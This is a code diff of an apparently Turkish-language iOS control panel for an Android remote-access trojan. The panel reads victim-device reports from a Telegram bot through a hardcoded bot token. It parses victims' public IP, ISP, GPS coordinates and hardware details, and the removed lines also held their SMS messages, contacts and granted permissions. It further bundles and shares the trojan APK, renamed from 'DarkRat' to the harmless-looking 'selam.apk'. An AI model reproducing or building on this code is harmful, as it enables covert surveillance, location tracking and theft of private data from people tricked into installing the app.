@@ -1,3 +1,4 @@
+// Sources/RAT/RAT.swift
 import Foundation
 import SwiftUI
 import UIKit
@@ -18,7 +19,7 @@ struct Cihaz: Codable, Identifiable {
     var board: String?
     var cpu_arch: String?
     var cpu_cores: Int?
-    var abis: [String]?
+    var abis: String?
     var ram_total: Int64?
     var ram_avail: Int64?
     var storage_total: Int64?
@@ -32,45 +33,18 @@ struct Cihaz: Codable, Identifiable {
     var uptime: Int64?
     var network_type: String?
     var wifi_connected: Bool?
-    var wifi_enabled: Bool?
     var public_ip: String?
     var isp: String?
     var city: String?
     var region: String?
     var country_name: String?
-    var app_package: String?
-    var app_version: String?
-    var app_version_code: Int64?
-    var target_sdk: Int?
-    var min_sdk: Int?
-    var permissions_declared: [String]?
-    var permissions_granted: [String]?
-    var sms_list: [SmsItem]?
-    var contacts_list: [ContactItem]?
     var location_lat: Double?
     var location_lon: Double?
-    var location_acc: Double?
-    var sensors: [Sensor]?
-    var emulator_flags: [String]?
-    var root_flags: [String]?
-    var sig_sha256: String?
-    var first_seen: String?
-    var last_seen: String?
-
-    struct SmsItem: Codable { var address: String?; var body: String?; var date: Int64? }
-    struct ContactItem: Codable { var name: String?; var number: String? }
-    struct Sensor: Codable {
-        var name: String?; var type: Int?; var vendor: String?; var version: Int?
-        var max_range: Double?; var resolution: Double?
-    }
 }
 
 struct TelegramUpdate: Codable { let update_id: Int; let message: TelegramMessage? }
-struct TelegramMessage: Codable { let message_id: Int; let caption: String?; let document: TelegramDoc? }
-struct TelegramDoc: Codable { let file_id: String; let file_name: String? }
+struct TelegramMessage: Codable { let message_id: Int; let text: String? }
 struct TelegramResp: Codable { let ok: Bool; let result: [TelegramUpdate]? }
-struct TelegramFileResp: Codable { let ok: Bool; let result: TelegramFile? }
-struct TelegramFile: Codable { let file_path: String? }
 
 enum CihazlarAPI {
     static let token = "9021287879:AAHMAzQZQ0wxS9GUGRAxwXkctngsI7Dq28c"
@@ -83,33 +57,78 @@ enum CihazlarAPI {
         
         var cihazlar: [Cihaz] = []
         for update in (resp.result ?? []).reversed() {
-            guard let msg = update.message, let doc = msg.document else { continue }
-            guard doc.file_name == "device.json" else { continue }
+            guard let msg = update.message, let text = msg.text else { continue }
+            guard text.contains("[RAT_DEVICE]") else { continue }
             
-            let getFileUrl = URL(string: api + "getFile?file_id=" + doc.file_id)!
-            let (fileData, _) = try await URLSession.shared.data(from: getFileUrl)
-            guard let fileResp = try? JSONDecoder().decode(TelegramFileResp.self, from: fileData),
-                  let path = fileResp.result?.file_path else { continue }
-            
-            let dlUrl = URL(string: "https://api.telegram.org/file/bot\(token)/\(path)")!
-            let (docData, _) = try await URLSession.shared.data(from: dlUrl)
-            
-            if var cihaz = try? JSONDecoder().decode(Cihaz.self, from: docData) {
-                cihaz.id = msg.message_id 
-                if !cihazlar.contains(where: { $0.device_id == cihaz.device_id }) {
-                    cihazlar.append(cihaz)
+            if let c = parseMessage(text, id: msg.message_id) {
+                if !cihazlar.contains(where: { $0.device_id == c.device_id }) {
+                    cihazlar.append(c)
                 }
             }
         }
         return cihazlar
     }
+    
+    private static func parseMessage(_ text: String, id: Int) -> Cihaz? {
+        var c = Cihaz(id: id, device_id: "")
+        let lines = text.components(separatedBy: "\n")
+        
+        for line in lines {
+            let parts = line.split(separator: ":", maxSplits: 1, omittingEmptySubsequences: false)
+            guard parts.count == 2 else { continue }
+            let key = parts[0].trimmingCharacters(in: .whitespaces)
+            let val = parts[1].trimmingCharacters(in: .whitespaces)
+            
+            switch key {
+            case "ID": c.device_id = val
+            case "Name": c.name = val
+            case "Model": c.model = val
+            case "Manufacturer": c.manufacturer = val
+            case "Android": c.android_version = val
+            case "Build ID": c.build_id = val
+            case "Fingerprint": c.fingerprint = val
+            case "Product": c.product = val
+            case "Hardware": c.hardware = val
+            case "Board": c.board = val
+            case "CPU": c.cpu_arch = val
+            case "ABI": c.abis = val
+            case "RAM": 
+                let ramParts = val.split(separator: "/")
+                if ramParts.count == 2 {
+                    c.ram_total = Int64(ramParts[0].trimmingCharacters(in: .whitespaces))
+                    c.ram_avail = Int64(ramParts[1].trimmingCharacters(in: .whitespaces))
+                }
+            case "Storage":
+                let stParts = val.split(separator: "/")
+                if stParts.count == 2 {
+                    c.storage_total = Int64(stParts[0].trimmingCharacters(in: .whitespaces))
+                    c.storage_free = Int64(stParts[1].trimmingCharacters(in: .whitespaces))
+                }
+            case "Screen": c.screen_res = val
+            case "Lang": c.language = val
+            case "TZ": c.timezone = val
+            case "Uptime": c.uptime = Int64(val)
+            case "Network": c.network_type = val
+            case "IP": c.public_ip = val
+            case "ISP": c.isp = val
+            case "Location": c.country_name = val
+            case "Lat/Lon":
+                let locParts = val.split(separator: ",")
+                if locParts.count == 2 {
+                    c.location_lat = Double(locParts[0].trimmingCharacters(in: .whitespaces))
+                    c.location_lon = Double(locParts[1].trimmingCharacters(in: .whitespaces))
+                }
+            default: break
+            }
+        }
+        return c.device_id.isEmpty ? nil : c
+    }
 
-    // APK'yi artik internetten indirmiyor, IPA'nin icinden aliyor
     static func apkIndir() async throws -> URL {
-        guard let bundleURL = Bundle.main.url(forResource: "DarkRat", withExtension: "apk") else {
+        guard let bundleURL = Bundle.main.url(forResource: "selam", withExtension: "apk") else {
             throw URLError(.fileDoesNotExist)
         }
-        let dst = FileManager.default.temporaryDirectory.appendingPathComponent("DarkRat.apk")
+        let dst = FileManager.default.temporaryDirectory.appendingPathComponent("selam.apk")
         try? FileManager.default.removeItem(at: dst)
         try FileManager.default.copyItem(at: bundleURL, to: dst)
         return dst
@@ -133,15 +152,12 @@ struct ATRATView: View {
                     Button { Task { await apkIndir() } } label: {
                         HStack {
                             Image(systemName: "square.and.arrow.up")
-                            Text(apkYukleniyor ? "Hazırlanıyor..." : "APK'yı Gönder")
+                            Text(apkYukleniyor ? "Hazırlanıyor..." : "selam.apk Gönder")
                                 .font(.subheadline.weight(.semibold))
                         }
                         .frame(maxWidth: .infinity)
                         .padding(.vertical, 10)
-                        .background(
-                            LinearGradient(colors: [accent.opacity(0.9), accent.opacity(0.55)],
-                                           startPoint: .topLeading, endPoint: .bottomTrailing)
-                        )
+                        .background(LinearGradient(colors: [accent.opacity(0.9), accent.opacity(0.55)], startPoint: .topLeading, endPoint: .bottomTrailing))
                         .foregroundColor(.white)
                         .clipShape(RoundedRectangle(cornerRadius: 10, style: .continuous))
                     }
@@ -217,42 +233,19 @@ struct CihazDetayView: View {
                     ATRow(key: "Ad", value: cihaz.name ?? "-")
                     ATRow(key: "Model", value: "\(cihaz.manufacturer ?? "") \(cihaz.model ?? "")")
                     ATRow(key: "Android", value: "\(cihaz.android_version ?? "-") (SDK \(cihaz.sdk ?? 0))")
-                    ATRow(key: "Fingerprint", value: cihaz.fingerprint ?? "-")
+                    ATRow(key: "ID", value: cihaz.device_id)
                 }
                 ATCard(title: "Donanım", accent: accent) {
-                    ATRow(key: "CPU", value: "\(cihaz.cpu_arch ?? "-") · \(cihaz.cpu_cores ?? 0) çekirdek")
+                    ATRow(key: "CPU", value: "\(cihaz.cpu_arch ?? "-")")
                     ATRow(key: "RAM", value: "\(bytes(cihaz.ram_total)) / boş \(bytes(cihaz.ram_avail))")
                     ATRow(key: "Depolama", value: "\(bytes(cihaz.storage_total)) / boş \(bytes(cihaz.storage_free))")
-                    ATRow(key: "Ekran", value: "\(cihaz.screen_res ?? "-") · \(cihaz.density_dpi ?? 0) dpi")
+                    ATRow(key: "Ekran", value: "\(cihaz.screen_res ?? "-")")
                 }
-                ATCard(title: "Ağ", accent: accent) {
-                    ATRow(key: "Bağlantı", value: cihaz.network_type ?? "-")
+                ATCard(title: "Ağ & Konum", accent: accent) {
                     ATRow(key: "Public IP", value: cihaz.public_ip ?? "-")
                     ATRow(key: "ISP", value: cihaz.isp ?? "-")
-                    ATRow(key: "Konum", value: "\(cihaz.city ?? "-"), \(cihaz.region ?? "-"), \(cihaz.country_name ?? "-")")
-                }
-                ATCard(title: "İzinler (verilen)", accent: accent) {
-                    ATRow(key: "", value: (cihaz.permissions_granted ?? []).joined(separator: ", "))
-                }
-                if let sms = cihaz.sms_list, !sms.isEmpty {
-                    ATCard(title: "SMS (\(sms.count))", accent: accent) {
-                        ForEach(Array(sms.prefix(30).enumerated()), id: \.offset) { _, s in
-                            ATRow(key: s.address ?? "", value: s.body ?? "")
-                        }
-                    }
-                }
-                if let cs = cihaz.contacts_list, !cs.isEmpty {
-                    ATCard(title: "Kişiler (\(cs.count))", accent: accent) {
-                        ForEach(Array(cs.prefix(50).enumerated()), id: \.offset) { _, c in
-                            ATRow(key: c.name ?? "", value: c.number ?? "")
-                        }
-                    }
-                }
-                if let lat = cihaz.location_lat, let lon = cihaz.location_lon {
-                    ATCard(title: "GPS", accent: accent) {
-                        ATRow(key: "lat,lon", value: "\(lat), \(lon)")
-                        ATRow(key: "doğruluk", value: "\(cihaz.location_acc ?? 0) m")
-                    }
+                    ATRow(key: "Konum", value: "\(cihaz.city ?? "-"), \(cihaz.region ?? "-")")
+                    ATRow(key: "lat/lon", value: "\(cihaz.location_lat ?? 0), \(cihaz.location_lon ?? 0)")
                 }
             }
             .padding(10)
